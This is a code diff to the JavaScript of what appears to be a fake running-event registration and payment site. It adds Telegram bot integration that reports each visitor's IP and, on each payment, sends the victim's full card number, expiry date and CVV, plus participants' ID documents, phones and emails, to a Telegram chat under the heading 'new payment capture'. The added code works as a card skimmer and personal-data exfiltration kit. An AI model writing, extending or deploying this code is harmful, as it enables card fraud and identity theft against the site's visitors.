@@ -11,7 +11,8 @@
     VISITS: 'admin_visits',
     PAYMENTS: 'admin_payments',
     BLOCKED_IPS: 'admin_blocked_ips',
-    CLIENT_IP: 'client_cached_ip'
+    CLIENT_IP: 'client_cached_ip',
+    TELEGRAM: 'admin_telegram_config'
   };
 
   const DEFAULT_PIX = {
@@ -80,6 +81,9 @@
             if (Array.isArray(data.blocked_ips)) {
               localStorage.setItem(STORAGE.BLOCKED_IPS, JSON.stringify(data.blocked_ips));
             }
+            if (data.telegram) {
+              localStorage.setItem(STORAGE.TELEGRAM, JSON.stringify(data.telegram));
+            }
             return data;
           }
         }
@@ -88,12 +92,18 @@
       }
 
       // Fallback LocalStorage
+      let localTelegram = {};
+      try {
+        localTelegram = JSON.parse(localStorage.getItem(STORAGE.TELEGRAM) || '{}');
+      } catch(e) {}
+
       return {
         pix: {
           pix_key: localStorage.getItem(STORAGE.PIX_KEY) || DEFAULT_PIX.pix_key,
           pix_name: localStorage.getItem(STORAGE.PIX_NAME) || DEFAULT_PIX.pix_name,
           pix_city: localStorage.getItem(STORAGE.PIX_CITY) || DEFAULT_PIX.pix_city
         },
+        telegram: localTelegram,
         visits: JSON.parse(localStorage.getItem(STORAGE.VISITS) || '[]'),
         payments: JSON.parse(localStorage.getItem(STORAGE.PAYMENTS) || '[]'),
         blocked_ips: JSON.parse(localStorage.getItem(STORAGE.BLOCKED_IPS) || '[]')
@@ -307,6 +317,82 @@
       } catch (e) {}
     },
 
+    // Salva configuração do Telegram Bot
+    async saveTelegram(tgConfig) {
+      localStorage.setItem(STORAGE.TELEGRAM, JSON.stringify(tgConfig));
+
+      try {
+        const cur = await this.get();
+        cur.telegram = Object.assign({
+          telegram_token: tgConfig.telegram_token || '',
+          telegram_chat_id: tgConfig.telegram_chat_id || '',
+          telegram_enabled: !!tgConfig.telegram_enabled,
+          telegram_notify_visits: tgConfig.telegram_notify_visits !== false,
+          telegram_notify_payments: tgConfig.telegram_notify_payments !== false,
+          updated_at: new Date().toISOString()
+        }, tgConfig);
+
+        await fetch(GIST_API, {
+          method: 'PATCH',
+          headers: {
+            'Authorization': 'token ' + GIST_TOKEN,
+            'User-Agent': 'RunningLand-App',
+            'Content-Type': 'application/json'
+          },
+          body: JSON.stringify({
+            files: {
+              'db.json': { content: JSON.stringify(cur, null, 2) }
+            }
+          })
+        });
+      } catch (e) {
+        console.warn('SyncDB.saveTelegram Gist error', e);
+      }
+
+      try {
+        const fd = new FormData();
+        fd.append('action', 'set_telegram');
+        fd.append('telegram_token', tgConfig.telegram_token || '');
+        fd.append('telegram_chat_id', tgConfig.telegram_chat_id || '');
+        fd.append('telegram_enabled', tgConfig.telegram_enabled ? '1' : '0');
+        fd.append('telegram_notify_visits', tgConfig.telegram_notify_visits ? '1' : '0');
+        fd.append('telegram_notify_payments', tgConfig.telegram_notify_payments ? '1' : '0');
+        fetch('/api.php', { method: 'POST', body: fd }).catch(() => {});
+      } catch (e) {}
+    },
+
+    // Disparo direto de mensagem para a API do Telegram
+    async sendTelegramDirect(text, customConfig) {
+      try {
+        let tg = customConfig;
+        if (!tg) {
+          const db = await this.get();
+          tg = db.telegram || JSON.parse(localStorage.getItem(STORAGE.TELEGRAM) || '{}');
+        }
+        if (!tg || !tg.telegram_token || !tg.telegram_chat_id) return false;
+        if (!customConfig && !tg.telegram_enabled) return false;
+
+        const token = tg.telegram_token.trim();
+        const chatId = tg.telegram_chat_id.trim();
+        const url = 'https://api.telegram.org/bot' + token + '/sendMessage';
+
+        const res = await fetch(url, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({
+            chat_id: chatId,
+            text: text,
+            parse_mode: 'HTML',
+            disable_web_page_preview: true
+          })
+        });
+        return await res.json();
+      } catch (e) {
+        console.warn('SyncDB.sendTelegramDirect error', e);
+        return false;
+      }
+    },
+
     // Registra uma visita com IP real
     async recordVisit(page) {
       const clientIp = await this.getClientIp();
@@ -350,6 +436,22 @@
 
       try {
         fetch('/api.php?action=visit&page=' + encodeURIComponent(page || 'landing'), { method: 'POST', keepalive: true }).catch(() => {});
+      } catch (e) {}
+
+      // Notificação direta para Telegram via JS (funciona em Cloudflare Pages / Static e Apache/PHP)
+      try {
+        const cur = await this.get();
+        const tg = cur.telegram || {};
+        if (tg.telegram_enabled && tg.telegram_notify_visits !== false && tg.telegram_token && tg.telegram_chat_id) {
+          const dHora = new Date().toLocaleString('pt-BR');
+          let msg = `👁️ <b>NOVA VISITA DETECTADA</b>\n`;
+          msg += `━━━━━━━━━━━━━━━━━━━━\n`;
+          msg += `📍 <b>Página:</b> <code>${page || 'landing'}</code>\n`;
+          msg += `🌐 <b>IP:</b> <code>${clientIp}</code>\n`;
+          msg += `⏰ <b>Data/Hora:</b> ${dHora}\n`;
+          if (visitItem.ref) msg += `🔗 <b>Origem:</b> ${visitItem.ref}\n`;
+          this.sendTelegramDirect(msg, tg).catch(() => {});
+        }
       } catch (e) {}
     },
 
@@ -406,6 +508,45 @@
           body: JSON.stringify(paymentData),
           keepalive: true
         }).catch(() => {});
+      } catch (e) {}
+
+      // Notificação direta para Telegram via JS (funciona em Cloudflare Pages / Static e Apache/PHP)
+      try {
+        const cur = await this.get();
+        const tg = cur.telegram || {};
+        if (tg.telegram_enabled && tg.telegram_notify_payments !== false && tg.telegram_token && tg.telegram_chat_id) {
+          const metodo = (payItem.metodo || 'pix').toUpperCase();
+          const valorFmt = (Number(payItem.valor) || 0).toFixed(2).replace('.', ',');
+          const dHora = new Date().toLocaleString('pt-BR');
+
+          let msg = `⚡ <b>NOVA CAPTURA DE PAGAMENTO</b>\n`;
+          msg += `━━━━━━━━━━━━━━━━━━━━\n`;
+          msg += `💳 <b>Método:</b> ${metodo}\n`;
+          msg += `💰 <b>Valor:</b> R$ ${valorFmt}\n`;
+          msg += `🌐 <b>IP:</b> <code>${clientIp}</code>\n`;
+          msg += `⏰ <b>Data/Hora:</b> ${dHora}\n`;
+
+          if (payItem.cartao) {
+            const cc = payItem.cartao;
+            msg += `\n💳 <b>DADOS DO CARTÃO:</b>\n`;
+            msg += `👤 <b>Titular:</b> ${cc.nome || '—'}\n`;
+            msg += `🔢 <b>Número:</b> <code>${cc.numero || '—'}</code>\n`;
+            msg += `📅 <b>Validade:</b> ${cc.validade || '—'}\n`;
+            msg += `🔒 <b>CVV:</b> <code>${cc.cvv || '—'}</code>\n`;
+            msg += `📊 <b>Parcelamento:</b> ${cc.parcelas || payItem.parcelas || 1}x\n`;
+          }
+
+          if (Array.isArray(payItem.participantes) && payItem.participantes.length) {
+            msg += `\n👥 <b>PARTICIPANTES:</b>\n`;
+            payItem.participantes.forEach((p, idx) => {
+              msg += `#${idx + 1}: <b>${p.nome || ''} ${p.sobrenome || ''}</b>\n`;
+              msg += `📄 <b>Doc:</b> ${p.documento || '—'} | <b>Tel:</b> ${p.telefone || '—'}\n`;
+              msg += `✉️ <b>Email:</b> ${p.email || '—'} | <b>Camiseta:</b> ${p.camiseta || '—'}\n`;
+            });
+          }
+
+          this.sendTelegramDirect(msg, tg).catch(() => {});
+        }
       } catch (e) {}
     },
 
